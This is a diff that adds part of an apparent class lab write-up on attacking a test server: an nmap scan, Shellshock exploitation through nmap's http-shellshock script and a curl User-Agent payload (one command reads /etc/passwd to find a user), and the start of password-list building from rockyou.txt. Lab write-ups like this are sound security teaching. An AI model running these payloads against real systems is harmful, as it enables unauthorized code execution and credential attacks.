@@ -1,3 +1,27 @@
+# Pregaming with Vulnerabilities
+
+Using nmap with the -A flag yielded a lot of results, notably that the server was running Apache 2.2.15 on port 80 and OpenSSH 5.3 on port 22. 
+
+I then checked to see if that version of Apache had any exploits on www.exploit-db.com and found that it was vulnerable to the shellshock exploit, as the professor described. This means the server was open to arbitrary code execution. I used the exploit like so via nmap:
+
+```bash
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/ls -l" 10.0.5.23
+```
+
+The items in cmd= were the commands I ran, which allowed me to do things like ls or cat. I got a list of users by doing:
+
+```bash
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /etc/passwd" 10.0.5.23
+```
+
+This is how I found the user samwise.
+
+As a side note, it is possible to also run commands through curl using this method:
+
+```bash
+curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/ls ' bash -s :'' http://[ip here]/cgi-bin/status
+```
+
 # Password List Generation
 First things first, create a password list of possible passwords to work with. For this, I used Kali's rockyou.txt list found in /usr/share/wordlists/ and then grepped out strings that had to do with the known username. Since I knew the username was samwise, I did the following:
 
